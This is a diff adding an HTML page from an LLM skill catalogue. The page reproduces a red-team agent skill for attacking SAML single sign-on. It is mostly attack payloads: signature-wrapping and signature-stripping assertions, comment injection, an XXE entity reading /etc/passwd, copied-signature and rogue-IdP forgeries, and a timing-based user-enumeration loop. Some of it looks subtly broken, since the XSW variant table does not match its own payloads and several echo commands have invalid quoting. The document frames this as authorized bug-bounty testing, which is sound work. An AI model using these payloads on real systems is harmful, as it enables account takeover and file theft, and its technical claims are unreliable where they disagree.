@@ -1,0 +1,266 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (admin@target.com&lt;!--evil--&gt;@attacker.com → some">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Fetch SP metadata first; 200 with &lt;EntityDescriptor&gt; confirms a SAML SP · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Fetch SP metadata first; 200 with &lt;EntityDescriptor&gt; confirms a SAML SP</h1>
+<p class="lede">Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (admin@target.com&lt;!--evil--&gt;@attacker.com → some</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-saml-12962ba6ba/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-saml-12962ba6ba-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-saml/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-saml/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting SSO flows, when SAML AssertionConsumerService is reachable, when chaining IdP-trust to SP-impersonation.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: standard Linux HTTP tooling (<code>curl</code>, <code>jq</code>).</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">TARGET=&quot;example.test&quot;
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Fetch SP metadata first; 200 with &lt;EntityDescriptor&gt; confirms a SAML SP
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/saml/metadata&quot; \
+  | tee &quot;$OUTPUT_DIR/saml-metadata.xml&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>20. SAML / SSO ATTACKS</h4><blockquote><p>SSO bugs frequently pay High–Critical. XML parsers are notoriously inconsistent.</p></blockquote><h5>Attack Surface</h5><pre><code class="language-bash"># Find SAML endpoints
+cat recon/$TARGET/urls.txt | grep -iE &quot;saml|sso|login.*redirect|oauth|idp|sp&quot;
+# Key endpoints: /saml/acs (assertion consumer service), /sso/saml, /auth/saml/callback</code></pre><h5>Attack 1: XML Signature Wrapping (XSW)</h5><pre><code class="language-xml">&lt;!-- BEFORE: valid assertion by user@company.com --&gt;
+&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;legit&quot;&gt;
+    &lt;NameID&gt;user@company.com&lt;/NameID&gt;
+    &lt;ds:Signature&gt;&lt;!-- Valid, covers ID=legit --&gt;&lt;/ds:Signature&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;
+
+&lt;!-- AFTER: inject evil assertion. Signature still validates (covers #legit).
+     App processes the FIRST assertion found = evil. --&gt;
+&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;evil&quot;&gt;
+    &lt;NameID&gt;admin@company.com&lt;/NameID&gt;  &lt;!-- Attacker-controlled --&gt;
+  &lt;/saml:Assertion&gt;
+  &lt;saml:Assertion ID=&quot;legit&quot;&gt;
+    &lt;NameID&gt;user@company.com&lt;/NameID&gt;
+    &lt;ds:Signature&gt;&lt;!-- Valid --&gt;&lt;/ds:Signature&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;</code></pre><h5>Attack 2: Comment Injection in NameID</h5><pre><code class="language-xml">&lt;!-- Attacker registers/controls account: admin@company.com.evil.com --&gt;
+&lt;NameID&gt;admin@company.com&lt;!----&gt;.evil.com&lt;/NameID&gt;
+&lt;!-- Signed canonical form (C14N without-comments strips the comment BEFORE
+     digest): &quot;admin@company.com.evil.com&quot; — the value the signature covers. --&gt;
+&lt;!-- App&#x27;s XML processor also strips the comment but only reads the text node
+     UP TO the comment boundary: &quot;admin@company.com&quot; — a DIFFERENT effective
+     identity than was signed. The discrepancy is the bug. --&gt;
+&lt;!-- Works when signer&#x27;s C14N and app&#x27;s text extraction disagree on comments.
+     CVE-2017-11428 (Ruby-SAML / OneLogin), CVE-2016-5697. --&gt;</code></pre><h5>Attack 3: Signature Stripping</h5><pre><code>1. Decode SAMLResponse: echo &quot;BASE64&quot; | base64 -d | xmllint --format - &gt; saml.xml
+2. Delete the entire &lt;Signature&gt; element
+3. Change NameID to admin@company.com
+4. Re-encode: base64 -w0 saml.xml  (POST binding = raw base64, NO compression; Redirect binding uses raw DEFLATE — not gzip)
+5. Submit — if server doesn&#x27;t verify signature presence = admin ATO</code></pre><h5>Attack 4: XXE in SAML Assertion</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;
+&lt;saml:Assertion&gt;
+  &lt;NameID&gt;&amp;xxe;&lt;/NameID&gt;
+&lt;/saml:Assertion&gt;</code></pre><h5>Attack 5: NameID Manipulation</h5><pre><code>Test these NameID values:
+- admin@company.com (generic admin)
+- administrator@company.com
+- support@target.com
+- Any email found in disclosed reports for this program
+- ${7*7} (SSTI if NameID gets rendered in a template)</code></pre><h5>Tools</h5><pre><code class="language-bash"># SAMLRaider (Burp extension) — automated XSW testing
+# BApp Store → SAMLRaider → intercept SAMLResponse → SAML Raider tab
+
+# Manual workflow:
+echo &quot;BASE64_SAML&quot; | base64 -d &gt; saml.xml
+# Edit saml.xml
+base64 -w0 saml.xml  # Re-encode
+# URL-encode the result before sending as SAMLResponse parameter</code></pre><h5>SAML Triage</h5><pre><code>XSW successful   = Critical (ATO any user)
+Sig stripping    = Critical (ATO any user)
+Comment injection = High (ATO admin)
+XXE in assertion = High (file read / SSRF)
+NameID manip     = Medium/High (depends on what NameID maps to)</code></pre><h4>Attack 6: The Fragile Lock — SAML Bypasses (Fedotkin, Dec 2025)</h4><p><strong>Source:</strong> https://portswigger.net/research/the-fragile-lock</p><p>The research by Alexander Fedotkin (Dec 2025) reveals entire classes of SAML bypasses rooted in parser differentials, canonicalization mismatches, and multi-signature confusion. Three key vectors:</p><h5>6a. Parser Differentials</h5><p>Different XML parsers (libxml2, Xerces, MSXML, System.Xml in .NET) disagree on:</p><ul><li><strong>XML comment boundaries</strong> — signer uses <code>C14N without comments</code>, verifier uses <code>C14N with comments</code>,<br>or vice versa. The effective signed value differs from the verified value.</li><li><strong>Whitespace normalization</strong> — <code>NameID</code> with trailing spaces, tab-vs-space between attributes,<br>namespace prefix expansion (xmlns:prefix vs inherited default namespace).</li><li><strong>Entity expansion order</strong> — Internal entity vs external entity processing order in the parser<br>pipeline can produce a post-parse DOM that differs from the pre-sign-verified canonical form.</li><li><strong>CDATA section handling</strong> — <code>&lt;NameID&gt;&lt;![CDATA[admin@company.com]]&gt;&lt;/NameID&gt;</code> vs<br><code>&lt;NameID&gt;admin@company.com&lt;/NameID&gt;</code> — some parsers strip CDATA, some keep it.</li></ul><p><strong>Detection script:</strong></p><pre><code class="language-bash"># Re-encode the same SAML assertion with multiple XML formatting variations.
+# If any variation produces a different NameID than what was signed → parser differential.
+
+# Variation 1 — Whitespace in element content
+echo &quot;&lt;saml:Assertion ID=&quot;legit&quot;&gt;&lt;NameID&gt;  admin@company.com  &lt;/NameID&gt;&lt;ds:Signature&gt;...&lt;/ds:Signature&gt;&lt;/saml:Assertion&gt;&quot; | base64
+
+# Variation 2 — CDATA wrapping
+echo &quot;&lt;saml:Assertion ID=&quot;legit&quot;&gt;&lt;NameID&gt;&lt;![CDATA[admin@company.com]]&gt;&lt;/NameID&gt;&lt;ds:Signature&gt;...&lt;/ds:Signature&gt;&lt;/saml:Assertion&gt;&quot; | base64
+
+# Variation 3 — Namespace redeclaration
+echo &quot;&lt;saml:Assertion xmlns:saml=&quot;urn:oasis:names:tc:SAML:2.0:assertion&quot; ID=&quot;legit&quot;&gt;&lt;NameID&gt;admin@evil.com&lt;/NameID&gt;&lt;ds:Signature&gt;...&lt;/ds:Signature&gt;&lt;/saml:Assertion&gt;&quot; | base64</code></pre><h5>6b. Multi-Signature / Signature Copy</h5><p>Some SPs accept assertions with MULTIPLE <code>&lt;ds:Signature&gt;</code> elements. An attacker can:</p><ol><li>Obtain a valid signature for ANY assertion (e.g., from a public SAML demo IdP or from a prior login).</li><li>Strip the original signed assertion, keeping only the <code>&lt;ds:Signature&gt;</code>.</li><li>Wrap a NEW evil assertion with the copied-signature element attached.</li></ol><pre><code class="language-xml">&lt;!-- Attacker copies a valid signature from any previously-seen SAML assertion --&gt;
+&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;evil&quot;&gt;
+    &lt;NameID&gt;admin@company.com&lt;/NameID&gt;
+    &lt;AttributeStatement&gt;
+      &lt;Attribute Name=&quot;Role&quot;&gt;&lt;AttributeValue&gt;Administrator&lt;/AttributeValue&gt;&lt;/Attribute&gt;
+    &lt;/AttributeStatement&gt;
+  &lt;/saml:Assertion&gt;
+  &lt;ds:Signature&gt;&lt;!-- Copied from another assertion; server verifies it exists, NOT what it covers --&gt;&lt;/ds:Signature&gt;
+&lt;/saml:Response&gt;</code></pre><h5>6c. New XSW Variants (XSW2–XSW8)</h5><p>Beyond the classic XSW1 (duplicate assertion injection), these variants circumvent modern SAML libraries that added position-based or ID-based signature binding:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Variant</th><th scope="col" style="text-align:left">Technique</th><th scope="col" style="text-align:left">Bypasses</th></tr></thead><tbody><tr><td style="text-align:left"><strong>XSW2</strong></td><td style="text-align:left">Move <code>&lt;ds:Signature&gt;</code> INSIDE a child element of the evil assertion</td><td style="text-align:left">Libraries that verify signature position relative to root</td></tr><tr><td style="text-align:left"><strong>XSW3</strong></td><td style="text-align:left">Split assertion across XML-comment boundaries in the reference URI</td><td style="text-align:left">Libraries that use URI-fragment matching</td></tr><tr><td style="text-align:left"><strong>XSW4</strong></td><td style="text-align:left">Inject a second <code>AssertionIDRef</code> / <code>AuthnStatement</code> inside the signed assertion</td><td style="text-align:left">Libraries that process all statements, not just first</td></tr><tr><td style="text-align:left"><strong>XSW5</strong></td><td style="text-align:left">Use <code>xml:id</code> / <code>ID</code> attribute on the INJECTED assertion matching the signed reference&#x27;s <code>URI</code></td><td style="text-align:left">Libraries that match by ID string, not DOM position</td></tr><tr><td style="text-align:left"><strong>XSW6</strong></td><td style="text-align:left">Namespace-prefix injection — declare an alias for the SAML namespace so the injected assertion uses a different prefix but same namespace</td><td style="text-align:left">Libraries that key on prefix string</td></tr><tr><td style="text-align:left"><strong>XSW7</strong></td><td style="text-align:left">XML External Entity (XXE) inside the signature-reference URI to poison the digest check</td><td style="text-align:left">Libraries that resolve entities during signature validation</td></tr><tr><td style="text-align:left"><strong>XSW8</strong></td><td style="text-align:left">XSLT transform injection in the <code>&lt;ds:Transform&gt;</code> element — transforms the post-signature DOM</td><td style="text-align:left">Libraries that apply transforms after verification</td></tr></tbody></table></div><p><strong>Probing script for XSW2–XSW5:</strong></p><pre><code class="language-python"># XSW2: Signature inside child element
+xsw2_payload = &#x27;&#x27;&#x27;&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;evil&quot;&gt;
+    &lt;NameID&gt;admin@company.com&lt;/NameID&gt;
+    &lt;ds:Signature&gt;&lt;!-- Copied valid signature --&gt;&lt;/ds:Signature&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;&#x27;&#x27;&#x27;
+
+# XSW3: Comment-split URI reference
+xsw3_payload = &#x27;&#x27;&#x27;&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;legit&quot;&gt;&lt;!-- ID actually referenced by signature URI --&gt;
+    ...
+  &lt;/saml:Assertion&gt;
+  &lt;saml:Assertion ID=&quot;evil&quot;&gt;&lt;!-- Not referenced but processed first --&gt;
+    &lt;NameID&gt;admin@company.com&lt;/NameID&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;&#x27;&#x27;&#x27;
+
+# XSW4: Extra statement inside the legit assertion
+xsw4_payload = &#x27;&#x27;&#x27;&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;legit&quot;&gt;
+    &lt;ds:Signature&gt;&lt;!-- Valid --&gt;&lt;/ds:Signature&gt;
+    &lt;saml:AuthnStatement&gt;&lt;!-- SP reads this one, overrides original --&gt;
+      &lt;saml:AuthnContext&gt;&lt;saml:AuthnContextClassRef&gt;urn:oasis:names:tc:SAML:2.0:ac:classes:PreviousSession&lt;/saml:AuthnContextClassRef&gt;&lt;/saml:AuthnContext&gt;
+    &lt;/saml:AuthnStatement&gt;
+    &lt;saml:AttributeStatement&gt;
+      &lt;saml:Attribute Name=&quot;Role&quot;&gt;&lt;saml:AttributeValue&gt;Administrator&lt;/saml:AttributeValue&gt;&lt;/saml:Attribute&gt;
+    &lt;/saml:AttributeStatement&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;&#x27;&#x27;&#x27;</code></pre><h5>Triage: Key Confusion Variant</h5><p>When the SP trusts MULTIPLE IdPs (common in federated environments), an assertion signed by IdP-A (attacker-controlled IdP) is sent to an SP that trusts IdP-B (victim IdP). If the SP does not validate <code>&lt;Issuer&gt;</code> or <code>&lt;AudienceRestriction&gt;</code>, the attacker-IdP-signed assertion grants access.</p><pre><code class="language-bash"># Test key confusion:
+# 1. Register as an IdP on a federated platform
+# 2. Sign an assertion for admin@company.com with YOUR IdP&#x27;s private key
+# 3. POST to victim SP&#x27;s AssertionConsumerService
+# 4. If SP accepts the assertion without checking Issuer = expected IdP → ATO</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>SAML without signature validation</strong> — unsigned assertions or <code>WantAssertionsSigned=&quot;false&quot;</code> are the primary SAML findings.</li><li><strong>XML signature wrapping (XSW)</strong> — classic SAML attack. Test all 8 XSW variants, not just #1.</li><li><strong>SAML Response replay</strong> — capturing and replaying a SAML Response within its validity window. Test NotOnOrAfter enforcement.</li><li><strong>SAML-to-JWT confusion</strong> — SAML assertions are XML; JWT is JSON. Don&#x27;t cross-apply attack techniques.</li><li><strong>SP metadata publicly accessible</strong> — accessing <code>/saml/metadata</code> is informational. The finding is what the metadata reveals (unsigned requests, weak algorithms).</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Recon: Metadata, Request Decoding, and Timing (merged from saml-sso-attack)</h4><p>The retired <code>auth/saml-sso-attack</code> skill is consolidated here. Its recon phases complement the attack list above: parse IdP metadata before choosing a technique, decode captured SAMLRequests with the correct binding (HTTP-Redirect uses raw DEFLATE, POST uses plain base64), and treat timing-based user enumeration as a hint requiring multiple samples, not proof.</p><h5>Phase 2 — Extract IdP Metadata</h5><pre><code class="language-bash">METADATA_URL=&quot;$1&quot;  # e.g., https://idp.target.com/saml2/idp/metadata.php
+
+echo &quot;[*] Extracting SAML metadata from $METADATA_URL&quot;
+
+METADATA=$(curl -sk --max-time 10 --connect-timeout 10 &quot;$METADATA_URL&quot; 2&gt;/dev/null)
+
+if [[ -z &quot;$METADATA&quot; ]]; then
+  echo &quot;[-] No metadata accessible&quot;
+  exit 1
+fi
+
+# Parse with Python
+echo &quot;$METADATA&quot; | python3 -c &quot;
+import sys
+from xml.etree import ElementTree as ET
+
+content = sys.stdin.read()
+root = ET.fromstring(content)
+
+# Namespaces
+ns = {&#x27;md&#x27;: &#x27;urn:oasis:names:tc:SAML:2.0:metadata&#x27;,
+      &#x27;ds&#x27;: &#x27;http://www.w3.org/2000/09/xmldsig#&#x27;}
+
+# Entity ID
+entity_id = root.get(&#x27;entityID&#x27;, &#x27;unknown&#x27;)
+print(f&#x27;Entity ID: {entity_id}&#x27;)
+
+# Signing certificates
+for cert_el in root.iter(&#x27;{http://www.w3.org/2000/09/xmldsig#}X509Certificate&#x27;):
+    cert = cert_el.text.strip()
+    print(f&#x27;Signing Cert ({len(cert)} chars): {cert[:60]}...&#x27;)
+
+# SSO endpoints
+for el in root.iter():
+    if &#x27;Binding&#x27; in el.attrib:
+        binding = el.attrib[&#x27;Binding&#x27;]
+        location = el.attrib.get(&#x27;Location&#x27;, &#x27;&#x27;)
+        if &#x27;HTTP-Redirect&#x27; in binding or &#x27;HTTP-POST&#x27; in binding:
+            print(f&#x27;Endpoint: {location} [{binding.split(\&quot;:\&quot;)[-1]}]&#x27;)
+
+# NameID formats
+for el in root.iter(&#x27;{urn:oasis:names:tc:SAML:2.0:metadata}NameIDFormat&#x27;):
+    print(f&#x27;NameID Format: {el.text}&#x27;)
+&quot; 2&gt;/dev/null</code></pre><h5>Phase 3 — Decode &amp; Analyze SAMLRequest</h5><pre><code class="language-bash">SAML_B64=&quot;$1&quot;  # from URL parameter or Burp
+
+echo &quot;[*] Decoding SAMLRequest&quot;
+
+echo &quot;$SAML_B64&quot; | python3 -c &quot;
+import sys, base64, zlib
+from xml.etree import ElementTree as ET
+
+raw = sys.stdin.read().strip()
+decoded = base64.b64decode(raw)
+try:
+    decompressed = zlib.decompress(decoded, -15)
+except:
+    decompressed = decoded
+
+xml = decompressed.decode(&#x27;utf-8&#x27;, errors=&#x27;replace&#x27;)
+print(xml[:3000])
+
+root = ET.fromstring(xml)
+print()
+print(&#x27;=== Analysis ===&#x27;)
+
+# Request ID
+req_id = root.get(&#x27;ID&#x27;, &#x27;none&#x27;)
+print(f&#x27;Request ID: {req_id}&#x27;)
+
+# Issuer
+issuer_el = root.find(&#x27;.//{urn:oasis:names:tc:SAML:2.0:assertion}Issuer&#x27;)
+if issuer_el is not None:
+    print(f&#x27;Issuer: {issuer_el.text}&#x27;)
+
+# ForceAuthn
+force = root.get(&#x27;ForceAuthn&#x27;, &#x27;false&#x27;)
+print(f&#x27;ForceAuthn: {force}&#x27;)
+
+# NameIDPolicy
+policy_el = root.find(&#x27;.//{urn:oasis:names:tc:SAML:2.0:protocol}NameIDPolicy&#x27;)
+if policy_el is not None:
+    allow_create = policy_el.get(&#x27;AllowCreate&#x27;, &#x27;false&#x27;)
+    fmt = policy_el.get(&#x27;Format&#x27;, &#x27;unspecified&#x27;)
+    print(f&#x27;NameIDPolicy: AllowCreate={allow_create}, Format={fmt}&#x27;)
+&quot; 2&gt;/dev/null</code></pre><h5>Phase 4 — SSO Timing-Based User Enumeration</h5><pre><code class="language-bash">SSO_HOST=&quot;$1&quot;  # SSO host, no scheme
+USERS_FILE=&quot;$2&quot;  # List of usernames/emails to test
+
+echo &quot;[*] SSO timing-based user enumeration&quot;
+
+# The technique: valid users produce a different response time than invalid users
+# because the server checks LDAP/AD before returning the SAML response
+
+while read -r user; do
+  START=$(date +%s%N)
+  curl -sk -o /dev/null --max-time 15 --connect-timeout 10 \
+    &quot;https://$SSO_HOST/sso/login?username=$user&amp;password=WRONG_PASS&quot; 2&gt;/dev/null
+  END=$(date +%s%N)
+  ELAPSED=$(( (END - START) / 1000000 ))
+
+  echo &quot;  $user: ${ELAPSED}ms&quot;
+  sleep 1
+done &lt; &quot;$USERS_FILE&quot; | sort -t: -k2 -rn | head -20
+
+echo &quot;[*] Users with significantly higher response times likely exist&quot;</code></pre><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-ato</code></strong> — SAML XSW with absent audience-restriction validation is the canonical SP-impersonation-of-admin chain. Chain primitive: XSW1 attack relocates signed assertion to a secondary position + injects evil assertion with <code>NameID=admin@target.com</code> in primary position + SP processes first assertion (the evil one) + SP doesn&#x27;t validate <code>&lt;AudienceRestriction&gt;</code> so an assertion intended for IdP-A is accepted by SP-B → admin ATO across federated tenant boundary.</li><li><strong><code>hunt-auth-bypass</code></strong> — SAML signature-stripping is the textbook auth-bypass pattern; this skill provides the SAML mechanics, hunt-auth-bypass provides the broader bypass-discipline. Chain primitive: capture valid SAMLResponse → regex-strip <code>&lt;ds:Signature&gt;</code> element entirely → modify <code>&lt;NameID&gt;</code> to admin → re-encode base64 → POST to <code>/saml/acs</code> → SP wantAssertionsSigned=false silently accepts → admin session issued without any cryptographic challenge.</li><li><strong><code>hunt-oauth</code></strong> — SAML-fronted OAuth issuers turn assertion-level bugs into token-level ATO. Chain primitive: SP issues OAuth bearer tokens after SAML assertion validation + XSW alters NameID to admin → SP&#x27;s token endpoint issues OAuth token bearing admin claims → all downstream OAuth-scoped APIs (admin API, billing API, user-management API) grant admin access from a single forged assertion.</li><li><strong><code>hunt-xxe</code></strong> — SAML assertions ARE XML; XXE in the assertion parser is a separate chain on top of XSW. Chain primitive: SAML parser without <code>disallow-doctype-decl</code> + <code>&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;</code> in assertion + <code>&lt;NameID&gt;&amp;xxe;&lt;/NameID&gt;</code> → SP renders/logs NameID → /etc/passwd contents leak in error response or audit log → file-read primitive on SAML SP infrastructure.</li><li><strong><code>security-arsenal</code></strong> — Pull the SAML/XSW Payload Catalog (XSW1-XSW8 templates, comment-injection variants for libxml/Xerces/MSXML parser differences, signature-wrapping with multiple Reference elements, key-confusion payloads where attacker-IdP-signed assertions are accepted by trust-naive SPs) and the always-rejected list for &quot;SAMLResponse accepted on the wrong endpoint&quot; claims that don&#x27;t actually validate.</li><li><strong><code>triage-validation</code></strong> — Run the Pre-Severity Gate before claiming Critical on a SAML &quot;vulnerability&quot; that only modifies non-security-relevant attributes (display name, locale) without altering NameID, AuthnContext, or role-bearing AttributeStatements. Theoretical XML manipulation that doesn&#x27;t cross an authorization boundary is Informational, not Critical — the auth-decision-changing step is the gate.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-saml">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-saml</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 fbda967748004b13f6771d1cf9de1fd438d562445001abb7cbf561f8add03fc0</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
